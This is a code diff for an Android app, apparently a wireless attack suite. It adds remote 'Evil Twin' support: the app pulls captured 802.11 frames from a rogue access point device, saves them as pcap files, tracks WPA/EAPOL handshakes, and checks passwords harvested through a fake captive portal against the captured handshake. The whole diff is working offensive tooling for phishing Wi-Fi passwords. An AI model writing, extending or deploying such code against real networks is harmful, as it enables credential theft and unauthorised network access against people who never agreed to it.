@@ -3,9 +3,11 @@ package com.swp81x.nrsuite
 import android.net.ConnectivityManager
 import android.net.Network
 import android.net.NetworkCapabilities
+import android.util.Base64
 import com.swp81x.nrsuite.core.credentials.CredentialSession
 import com.swp81x.nrsuite.core.credentials.CredentialSource
 import com.swp81x.nrsuite.core.eapol.EapolHandshake
+import com.swp81x.nrsuite.core.eapol.EapolHandshakeTracker
 import com.swp81x.nrsuite.core.network.RemotePortalEventEntry
 import com.swp81x.nrsuite.core.network.RemotePortalStatus
 import com.swp81x.nrsuite.core.network.RemotePortalSubmissionEntry
@@ -13,8 +15,10 @@ import com.swp81x.nrsuite.core.network.RemoteWifiNetwork
 import com.swp81x.nrsuite.core.network.RemoteWifiScanState
 import com.swp81x.nrsuite.core.portal.PortalHtmlRenderer
 import com.swp81x.nrsuite.core.portal.PortalSessionMetrics
+import com.swp81x.nrsuite.core.pcap.PcapWriter
 import com.swp81x.nrsuite.core.portal.portalVisitorFromJson
 import com.swp81x.nrsuite.core.wpa.WpaHandshake
+import com.swp81x.nrsuite.core.wpa.WpaHandshakeTracker
 import java.io.File
 import java.io.IOException
 import java.net.HttpURLConnection
@@ -286,6 +290,112 @@ private suspend fun MainViewModel.refreshRemotePortalCaptureImpl(
     }
 }
 
+private fun MainViewModel.processRemoteCaptureFrame(frame: ByteArray) {
+    if (frame.isEmpty()) return
+    remoteCapturePcapWriter?.writePacket(frame)
+
+    remoteCaptureEapolTracker?.onFrame(frame)?.handshake?.let { handshake ->
+        _portalHandshake.value = handshake.copy()
+    }
+
+    remoteCaptureWpaTracker?.onFrame(frame)?.completeHandshake?.let { complete ->
+        val signature = buildString {
+            append(complete.bssid?.contentHashCode() ?: 0)
+            append('|').append(complete.station?.contentHashCode() ?: 0)
+            append('|').append(complete.aNonce?.contentHashCode() ?: 0)
+            append('|').append(complete.sNonce?.contentHashCode() ?: 0)
+            append('|').append(complete.m1ReplayCounter)
+            append('|').append(complete.m2ReplayCounter)
+        }
+        if (signature != remoteCaptureLastHandshakeSignature) {
+            remoteCaptureLastHandshakeSignature = signature
+            _portalWpaHandshake.value = complete
+            appendLog("Remote Evil Twin handshake capture complete.", tag = "remote-portal")
+            verifyEvilTwinPasswordsImpl(forceReevaluate = true)
+        }
+    }
+}
+
+internal fun MainViewModel.finishRemoteEvilTwinCaptureImpl() {
+    runCatching { remoteCapturePcapWriter?.close() }
+    remoteCapturePcapWriter = null
+    remoteCaptureEapolTracker = null
+    remoteCaptureWpaTracker = null
+    remoteCaptureSessionId = 0L
+    remoteCaptureLastSeq = 0L
+    remoteCaptureLastHandshakeSignature = ""
+}
+
+private suspend fun MainViewModel.syncRemoteEvilTwinCaptureImpl(
+    connection: RemotePortalConnection,
+) {
+    if (_portalMode.value != "evil_twin") return
+
+    val statusResponse = remotePortalHttpRequest(
+        connection,
+        "GET",
+        "/api/v1/portal/capture/status",
+    )
+    if (statusResponse == null || statusResponse.code !in 200..299) return
+    val statusJson = runCatching { JSONObject(statusResponse.body) }.getOrNull() ?: return
+    if (!statusJson.optBoolean("ok", false)) return
+
+    val sessionId = statusJson.optLong("session_id", 0L)
+    val captureActive = statusJson.optBoolean("active", false)
+    val nextSeq = statusJson.optLong("next_seq", 0L)
+    if (sessionId != 0L && sessionId != remoteCaptureSessionId) {
+        remoteCaptureSessionId = sessionId
+        remoteCaptureLastSeq = 0L
+        remoteCaptureLastHandshakeSignature = ""
+    }
+
+    var after = remoteCaptureLastSeq
+    while (true) {
+        val framesResponse = remotePortalHttpRequest(
+            connection,
+            "GET",
+            "/api/v1/portal/capture/frames",
+            "after=$after&limit=8",
+        )
+        if (framesResponse == null || framesResponse.code !in 200..299) break
+        val framesJson = runCatching { JSONObject(framesResponse.body) }.getOrNull() ?: break
+        val frames = framesJson.optJSONArray("frames") ?: break
+        if (frames.length() == 0) break
+
+        for (index in 0 until frames.length()) {
+            val item = frames.optJSONObject(index) ?: continue
+            val seq = item.optLong("seq", 0L)
+            val encoded = item.optString("data", "")
+            val frame = runCatching {
+                Base64.decode(encoded, Base64.DEFAULT)
+            }.getOrNull()
+            if (frame != null && frame.isNotEmpty()) {
+                processRemoteCaptureFrame(frame)
+            }
+            if (seq > remoteCaptureLastSeq) remoteCaptureLastSeq = seq
+        }
+
+        if (remoteCaptureLastSeq > after) {
+            remotePortalHttpRequest(
+                connection,
+                "POST",
+                "/api/v1/portal/capture/ack",
+                "through=$remoteCaptureLastSeq",
+            )
+            after = remoteCaptureLastSeq
+        }
+        if (frames.length() < 8) break
+    }
+
+    if (!captureActive && remoteCapturePcapWriter != null &&
+        remoteCaptureLastSeq >= (if (nextSeq > 0) nextSeq - 1 else 0)
+    ) {
+        runCatching { remoteCapturePcapWriter?.close() }
+        remoteCapturePcapWriter = null
+        appendLog("Remote Evil Twin capture drained.", tag = "remote-portal")
+    }
+}
+
 internal suspend fun MainViewModel.refreshRemotePortalStatusImpl(feature: RemotePortalFeature) {
     // Do not compete with template upload/start/stop transitions. The screen
     // polls every few seconds, and concurrent requests during a SoftAP change
@@ -360,6 +470,9 @@ internal suspend fun MainViewModel.refreshRemotePortalStatusImpl(feature: Remote
         message = if (parsed.running) "Remote portal session active." else "",
     )
     refreshRemotePortalCaptureImpl(connection)
+    if (feature == RemotePortalFeature.EVIL_TWIN) {
+        syncRemoteEvilTwinCaptureImpl(connection)
+    }
 }
 
 internal fun MainViewModel.startRemotePortalImpl(
@@ -394,6 +507,7 @@ internal fun MainViewModel.startRemotePortalImpl(
         return
     }
     _remotePortalBusy.value = true
+    finishRemoteEvilTwinCaptureImpl()
     _remotePortalEvents.value = emptyList()
     _remotePortalSubmissions.value = emptyList()
     remotePortalLastProcessedSubmissionId = 0L
@@ -463,6 +577,25 @@ internal fun MainViewModel.startRemotePortalImpl(
                         updatedAtMs = System.currentTimeMillis(),
                     )
                 }
+                if (feature == RemotePortalFeature.EVIL_TWIN) {
+                    remoteCaptureEapolTracker = EapolHandshakeTracker()
+                    remoteCaptureWpaTracker = WpaHandshakeTracker()
+                    activePortalTargetBssid = cleanBssid
+                    if (_evilTwinSavePcap.value) {
+                        val captureDir = File(app.filesDir, "EvilTwin")
+                        if (captureDir.exists() || captureDir.mkdirs()) {
+                            val macName = cleanBssid.replace(":", "").uppercase()
+                            val captureFile = File(
+                                captureDir,
+                                "${macName}_remoteeviltwin_${System.currentTimeMillis()}.pcap",
+                            )
+                            remoteCapturePcapFile = captureFile
+                            remoteCapturePcapWriter = runCatching {
+                                PcapWriter(captureFile)
+                            }.getOrNull()
+                        }
+                    }
+                }
                 synchronized(credentialLock) {
                     activeCredentialSession = CredentialSession(
                         id = System.currentTimeMillis().toString(),
@@ -476,7 +609,7 @@ internal fun MainViewModel.startRemotePortalImpl(
                         channel = channel.coerceIn(1, 13),
                         startedAt = timestampNow(),
                         endedAt = null,
-                        pcapPath = null,
+                        pcapPath = remoteCapturePcapFile?.absolutePath,
                         credentials = emptyList(),
                     )
                 }
@@ -540,9 +673,9 @@ internal fun MainViewModel.stopRemotePortalImpl(feature: RemotePortalFeature) {
                 appendRemotePortalLogImpl("${feature.label}: stop requested.")
                 _toastMessage.value = "Remote ${feature.label} stopping; reconnect to the management AP."
                 scope.launch {
-                    // Allow the final status/submission poll to run before closing
-                    // the credential session.
-                    delay(2_000)
+                    // Allow the final status, submission, and capture-drain poll
+                    // to run before closing the credential session.
+                    delay(5_000)
                     finishActiveCredentialSession()
                 }
             } else if (response != null) {
